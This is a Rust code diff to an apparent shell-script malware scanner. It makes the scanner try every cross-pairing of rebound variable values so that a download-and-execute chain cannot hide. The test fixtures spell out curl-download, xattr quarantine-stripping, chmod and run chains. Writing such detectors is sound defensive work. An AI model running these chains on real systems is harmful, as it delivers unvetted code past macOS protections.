@@ -30,6 +30,8 @@ const MAX_VARS: usize = 64;
 const MAX_CANDIDATES: usize = 4;
 /// Texts one token fans out to through variable candidates.
 const MAX_VARIANTS: usize = 8;
+/// Variant combinations one command runs under, across its tokens.
+const MAX_COMBOS: usize = 2 * MAX_VARIANTS;
 /// Command bytes re-run for extra variants per scan; past it commands run once
 /// on their raw tokens.
 const MAX_FAN_BYTES: usize = 8 * 1024 * 1024;
@@ -580,9 +582,35 @@ fn has_args(rest: &[String]) -> bool {
 
 const SUDO_ARG_FLAGS: [&str; 8] = ["-u", "-g", "-h", "-p", "-C", "-r", "-t", "-U"];
 
-/// Runs `piece` once per variable-candidate variant: variant `i` takes each
-/// token's `i`-th text (wrapping), so every candidate of a rebound variable
-/// is tried and no assignment can hide a step.
+/// Index choices (one per token) tried for a command: first every candidate
+/// of each token (index `i` for all, wrapping), then the cross product of the
+/// tokens' variants, until `MAX_COMBOS`. Never empty.
+fn combos(per: &[Vec<String>]) -> Vec<Vec<usize>> {
+    let n = per.iter().map(Vec::len).max().unwrap_or(1);
+    let mut out: Vec<Vec<usize>> = (0..n)
+        .map(|i| per.iter().map(|p| i % p.len()).collect())
+        .collect();
+    let varying: Vec<usize> = (0..per.len()).filter(|&t| per[t].len() > 1).collect();
+    let mut odo = vec![0usize; per.len()];
+    // At most `n` of the combinations visited repeat an index-paired one.
+    while out.len() < MAX_COMBOS && !varying.is_empty() {
+        if !out.contains(&odo) {
+            out.push(odo.clone());
+        }
+        let Some(&t) = varying.iter().rev().find(|&&t| odo[t] + 1 < per[t].len()) else {
+            break;
+        };
+        odo[t] += 1;
+        for &u in varying.iter().filter(|&&u| u > t) {
+            odo[u] = 0;
+        }
+    }
+    out
+}
+
+/// Runs `piece` once per combination of variable-candidate variants (see
+/// [`combos`]), so every candidate of a rebound variable, and every pairing
+/// of two variables in one command, is tried and no assignment can hide a step.
 fn run_command(piece: &str, depth: usize, chain: &mut Chain) {
     let piece = truncate(piece, MAX_COMMAND_BYTES);
     let toks = tokens(piece);
@@ -595,12 +623,14 @@ fn run_command(piece: &str, depth: usize, chain: &mut Chain) {
     };
     // Each extra variant is charged to the command and byte budgets.
     let room = MAX_COMMANDS.saturating_sub(chain.commands);
-    let n = per.iter().map(Vec::len).max().unwrap_or(1).min(1 + room);
+    let mut picks = combos(&per);
+    picks.truncate(1 + room);
+    let n = picks.len();
     chain.commands += n - 1;
     chain.fan_bytes += piece.len() * (n - 1);
     chain.cd_temp = false;
-    for i in 0..n {
-        let variant = per.iter().map(|p| p[i % p.len()].clone()).collect();
+    for pick in picks {
+        let variant = per.iter().zip(&pick).map(|(p, &i)| p[i].clone()).collect();
         run_tokens(variant, depth, chain);
     }
 }
@@ -1292,7 +1322,7 @@ mod tests {
         run_text(&text, 0, &mut chain);
         assert!(chain.fan_bytes > 0);
         assert!(chain.commands <= MAX_COMMANDS);
-        assert!(chain.fan_bytes <= MAX_FAN_BYTES + MAX_VARIANTS * MAX_COMMAND_BYTES);
+        assert!(chain.fan_bytes <= MAX_FAN_BYTES + MAX_COMBOS * MAX_COMMAND_BYTES);
     }
 
     /// With the fan-out budget spent, commands run once on their raw tokens.
@@ -1516,6 +1546,41 @@ mod tests {
         // A later step on another path is not the chain.
         let other = "curl --output-dir /tmp/d -O https://example.invalid/tool; xattr -c /tmp/tool; chmod +x /tmp/tool; /tmp/tool";
         assert_eq!(weight(other), 0);
+    }
+
+    /// `--output-dir $D -o $F` with several values each is tried crossed, not
+    /// paired by index.
+    #[test]
+    fn cross_pairing() {
+        let head = "D=/var/tmp\nD=$HOME\nF=x\nF=y\ncurl --output-dir $D -o $F U\n";
+        // Only D's first value with F's second names this file.
+        let hit = format!("{head}xattr -c /var/tmp/y; chmod +x /var/tmp/y; /var/tmp/y");
+        assert_eq!(weight(&hit), 15);
+        let miss = format!("{head}xattr -c /var/tmp/z; chmod +x /var/tmp/z; /var/tmp/z");
+        assert_eq!(weight(&miss), 0);
+        // Index-paired values are still tried.
+        let paired = format!("{head}xattr -c /var/tmp/x; chmod +x /var/tmp/x; /var/tmp/x");
+        assert_eq!(weight(&paired), 15);
+    }
+
+    /// The product of many-valued tokens stays within `MAX_COMBOS`, and every
+    /// token's every value is still tried.
+    #[test]
+    fn combo_cap() {
+        let per: Vec<Vec<String>> = (0..6).map(|_| v(&["a", "b", "c", "d"])).collect();
+        let picks = combos(&per);
+        assert_eq!(picks.len(), MAX_COMBOS);
+        for t in 0..per.len() {
+            for i in 0..4 {
+                assert!(picks.iter().any(|p| p[t] == i), "token {t} value {i}");
+            }
+        }
+        let mut seen = picks.clone();
+        seen.sort();
+        seen.dedup();
+        assert_eq!(seen.len(), picks.len());
+        assert_eq!(combos(&[]).len(), 1);
+        assert_eq!(combos(&[v(&["a"]), v(&["b"])]).len(), 1);
     }
 
     fn eval(name: &str, body: &[u8]) -> Option<MatchedSignal> {
